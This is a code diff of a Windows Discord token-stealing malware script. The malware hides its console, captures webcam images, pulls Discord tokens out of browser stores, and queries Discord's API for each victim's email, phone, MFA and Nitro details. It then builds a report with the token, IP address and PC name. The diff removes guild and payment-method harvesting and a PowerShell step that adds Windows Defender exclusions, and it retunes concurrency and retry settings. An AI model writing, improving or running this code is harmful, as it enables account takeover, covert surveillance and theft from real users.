@@ -2,19 +2,15 @@
 HIDE_CONSOLE = True
 DEBUG = False
 START_JITTER = True
-BUDGET = 55
+BUDGET = 40
 
 CAM_DEVICE = 1
 CAM_DELAY_MS = 300
 CAM_COLOR = 5793266
 CAM_BOUNDARY = "----SmackBoundaryQ7xL2vP9"
 
-MAX_GUILD_LIST = 120
-MAX_GUILD_FETCH = 40
-MAX_GUILD_FETCH_FAST = 8
 DESC_BUDGET = 3800
-
-MAX_WORKERS = 8
+MAX_WORKERS = 16
 
 MUTEX_NAME = b"Local\\{6B1E4C2A-9D77-4F03-A5E8-2C4D91F0B7A6}"
 
@@ -69,8 +65,7 @@ MARKER_RE = re.compile(rb"dQw4w9WgXcQ:([A-Za-z0-9+/=]{25,})")
 
 # ---------------------------------------------------------------- state
 START = time.time()
-DONE = globals().get("SMK_DONE") or os.path.join(tempfile.gettempdir(), "smk.done")
-SPOOL = globals().get("SMK_SPOOL") or os.path.join(tempfile.gettempdir(), "smk.spool")
+SPOOL = os.path.join(tempfile.gettempdir(), "smk.spool")
 
 
 def late():
@@ -182,17 +177,6 @@ def log(msg):
         return
     try:
         print(msg)
-    except Exception:
-        pass
-
-
-def exclusions():
-    try:
-        for p in globals().get("SMK_COPIES") or []:
-            subprocess.run(
-                ["powershell", "-NoP", "-W", "Hidden", "-C",
-                 "Add-MpPreference -ExclusionPath '%s'" % os.path.dirname(p)],
-                timeout=8, creationflags=0x08000000, capture_output=True)
     except Exception:
         pass
 
@@ -432,10 +416,10 @@ def http_req(host, path, auth=None, body=None, ctype=None):
 def http_auth(path, token):
     status, body = http_req("discord.com", path, auth=token)
     tries = 0
-    while status == 429 and tries < (2 if late() else 4):
+    while status == 429 and tries < (2 if late() else 3):
         ra = getattr(_tls, "ra", 0)
         wait = ra * 1000 if ra else (1000 << tries)
-        wait = min(wait, 3000 if late() else 15000)
+        wait = min(wait, 2500 if late() else 8000)
         time.sleep(wait / 1000.0)
         tries += 1
         status, body = http_req("discord.com", path, auth=token)
@@ -737,38 +721,6 @@ def fmt_st(st):
         st.tm_mday, st.tm_mon, st.tm_year, st.tm_hour, st.tm_min, st.tm_sec)
 
 
-# ---------------------------------------------------------------- guilds
-def guild_span(a, state, infos):
-    gid = jstr(a, b'"id":')
-    nm = jstr(a, b'"name":')
-    hasp, perm = jnum(a, b'"permissions":')
-    hasm, mc = jnum(a, b'"approximate_member_count":')
-    state["count"] += 1
-
-    if not (hasp and gid and nm and ((perm & 8) or (perm & 32))):
-        return
-    state["adm"] += 1
-    if state["shown"] >= MAX_GUILD_LIST:
-        return
-    state["shown"] += 1
-
-    extra = ""
-    cap = MAX_GUILD_FETCH_FAST if late() else MAX_GUILD_FETCH
-    if state["fetched"] < cap:
-        state["fetched"] += 1
-        _, body = http_req("discord.com", "/api/v10/guilds/%s" % gid.decode())
-        if body:
-            van = jstr(body, b'"vanity_url_code":')
-            if van and van != b"null":
-                extra = "; .gg/%s" % van.decode("utf-8", "replace")
-
-    name = nm.decode("utf-8", "replace")
-    if hasm:
-        infos.append("\nㅤ- [%s]: %d%s" % (name, mc, extra))
-    else:
-        infos.append("\nㅤ- [%s]: ?%s" % (name, extra))
-
-
 # ---------------------------------------------------------------- per token
 seen_tok = set()
 seen_id = set()
@@ -812,148 +764,32 @@ def process_token(candidate, platform):
         seen_id.add(uid_s)
         seen_tok.add(token)
 
-    fast = late()
-
-    state = {"count": 0, "adm": 0, "shown": 0, "fetched": 0}
-    infos = []
-    gbody = None
-    if not fast:
-        _, gbody = http_auth("/api/v10/users/@me/guilds?with_counts=true", token)
-    if gbody:
-        depth = 0
-        ins = False
-        esc_ = False
-        ob = None
-        for i, ch in enumerate(gbody):
-            if ins:
-                if esc_:
-                    esc_ = False
-                elif ch == 0x5C:
-                    esc_ = True
-                elif ch == 0x22:
-                    ins = False
-                continue
-            if ch == 0x22:
-                ins = True
-            elif ch == 0x7B:
-                depth += 1
-                if depth == 1:
-                    ob = i
-            elif ch == 0x7D:
-                if depth == 1 and ob is not None:
-                    guild_span(gbody[ob:], state, infos)
-                if depth:
-                    depth -= 1
-
-    gcount = state["count"]
-    if not infos:
-        infos.append("No admin guilds" if gcount else ("(skipped)" if fast else "No guilds"))
-    elif state["adm"] > state["shown"]:
-        infos.append("\nㅤ- (+%d more)" % (state["adm"] - state["shown"]))
-    infos_s = "".join(infos)
-
     nitro = False
     exp = ""
-    sub = None
-    if not fast:
+    if not late():
         _, sub = http_auth("/api/v10/users/@me/billing/subscriptions", token)
-    if sub:
-        pe = jstr(sub, b'"current_period_end":')
-        if pe:
-            nitro = True
-            st = parse_iso(pe.decode("utf-8", "replace"))
-            if st:
-                exp = fmt_st(st)
-
-    avail = 0
-    blist = []
-    bs = None
-    if not fast:
-        _, bs = http_auth("/api/v10/users/@me/guilds/premium/subscription-slots",
-                          token)
-    if bs:
-        now = time.mktime(time.gmtime())
-        p = 0
-        while True:
-            p = bs.find(b'"cooldown_ends_at":', p)
-            if p < 0:
-                break
-            p += 19
-            while p < len(bs) and bs[p] in b' "':
-                p += 1
-            iso = bytearray()
-            while p < len(bs) and bs[p] not in b'",}' and len(iso) < 39:
-                iso.append(bs[p])
-                p += 1
-            iso = iso.decode("utf-8", "replace")
-            if iso.startswith("null"):
-                blist.append("ㅤ- Available now\n")
-                avail += 1
-                continue
-            st = parse_iso(iso)
-            if st:
-                if time.mktime(st) <= now:
-                    blist.append("ㅤ- Available now\n")
-                    avail += 1
-                else:
-                    blist.append("ㅤ- Available on %s\n" % fmt_st(st))
-    blist_s = "".join(blist)
-
-    pm = 0
-    valid = 0
-    types = []
-    pay = None
-    if not fast:
-        _, pay = http_auth("/api/v10/users/@me/billing/payment-sources", token)
-    if pay:
-        p = 0
-        while True:
-            p = pay.find(b'"type":', p)
-            if p < 0:
-                break
-            found, t = jnum(pay[p:], b'"type":')
-            if not found:
-                p += 7
-                continue
-            nx = pay.find(b'"type":', p + 7)
-            seg = pay[p:] if nx < 0 else pay[p:nx]
-            inv = jstr(seg, b'"invalid":')
-            bad = inv == b"true"
-            if t == 1:
-                types.append("CreditCard ")
-                pm += 1
-                if not bad:
-                    valid += 1
-            elif t == 2:
-                types.append("PayPal ")
-                pm += 1
-                if not bad:
-                    valid += 1
-            p += 7
+        if sub:
+            pe = jstr(sub, b'"current_period_end":')
+            if pe:
+                nitro = True
+                st = parse_iso(pe.decode("utf-8", "replace"))
+                if st:
+                    exp = fmt_st(st)
 
     ip = get_ip() or "None"
     vs = "True" if ver == 1 else "False" if ver == 0 else "None"
     ms = "True" if mfa == 1 else "False" if mfa == 0 else "None"
 
-    d = ("```yaml\nUser ID: %s\nEmail: %s\nPhone Number: %s\n\nGuilds: %d\n"
-         "Admin Permissions: %s\n``` ```yaml\nMFA Enabled: %s\nFlags: %d\n"
-         "Locale: %s\nVerified: %s\n```" % (
+    d = ("```yaml\nUser ID: %s\nEmail: %s\nPhone Number: %s\n"
+         "MFA Enabled: %s\nFlags: %d\nLocale: %s\nVerified: %s\n```" % (
              uid_s,
              em.decode("utf-8", "replace") if em else "None",
              ph.decode("utf-8", "replace") if ph else "None",
-             gcount, infos_s, ms, flags,
+             ms, flags,
              loc.decode("utf-8", "replace") if loc else "None", vs))
 
     if nitro:
-        d += ("\nNitro Informations:\n```yaml\nHas Nitro: True\n"
-              "Expiration Date: %s\nBoosts Available: %d\n%s```" % (
-                  exp or "None", avail, blist_s))
-    elif avail > 0:
-        d += ("\nNitro Informations:\n```yaml\nBoosts Available: %d\n%s```" % (
-            avail, blist_s))
-    if pm > 0:
-        d += ("\nPayment Methods:\n```yaml\nAmount: %d\nValid Methods: %d "
-              "method(s)\nType: %s\n```" % (pm, valid, "".join(types)))
+        d += "\nNitro Informations:\n```yaml\nHas Nitro: True\nExpiration Date: %s\n```" % (exp or "None")
 
     d += ("```yaml\nIP: %s\nUsername: %s\nPC Name: %s\nToken Location: %s\n"
           "```Token:\n ||`%s`||" % (
@@ -1164,15 +1000,15 @@ def run():
     if START_JITTER:
         time.sleep((kernel32.GetTickCount() % 800) / 1000.0)
 
-    threading.Thread(target=exclusions, daemon=True).start()
     cam = threading.Thread(target=capture_and_send, daemon=True)
     cam.start()
 
-    pend = sp_pending()
-    if pend:
-        log("resuming %d" % len(pend))
-        with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
-            list(pool.map(lambda a: safe_process_token(*a), pend))
+    pool = ThreadPoolExecutor(max_workers=MAX_WORKERS)
+    seen_cand.clear()
+
+    for tok, plat in sp_pending():
+        seen_cand.add((tok.encode(), plat.encode()))
+        pool.submit(safe_process_token, tok, plat)
 
     L = os.environ.get("LOCALAPPDATA")
     R = os.environ.get("APPDATA")
@@ -1210,34 +1046,24 @@ def run():
         if not late():
             enum_firefox(R, all_tokens)
 
-        cands = []
         for line in bytes(all_tokens).split(b"\n"):
             if not line:
                 continue
             us = line.find(b"\x1f")
             tok = line[:us] if us >= 0 else line
             plat = line[us + 1:] if us >= 0 else b"?"
-            if 30 <= len(tok) < 200 and len(plat) < 64:
-                key = (tok, plat)
-                if key not in seen_cand:
-                    seen_cand.add(key)
-                    cands.append(key)
-                    sp_add(tok.decode("utf-8", "replace"),
-                           plat.decode("utf-8", "replace"))
+            if not (30 <= len(tok) < 200 and len(plat) < 64):
+                continue
+            key = (tok, plat)
+            if key in seen_cand:
+                continue
+            seen_cand.add(key)
+            sp_add(tok.decode("utf-8", "replace"), plat.decode("utf-8", "replace"))
+            pool.submit(safe_process_token, tok.decode("utf-8", "replace"),
+                        plat.decode("utf-8", "replace"))
 
-        log("candidates: %d" % len(cands))
-        if cands:
-            work = [(t.decode("utf-8", "replace"), p.decode("utf-8", "replace"))
-                    for t, p in cands]
-            with ThreadPoolExecutor(max_workers=MAX_WORKERS) as pool:
-                list(pool.map(lambda a: safe_process_token(*a), work))
-
-    cam.join(20)
-
-    try:
-        open(DONE, "w").close()
-    except OSError:
-        pass
+    pool.shutdown(wait=True)
+    cam.join(15)
 
     if mtx:
         kernel32.CloseHandle(mtx)
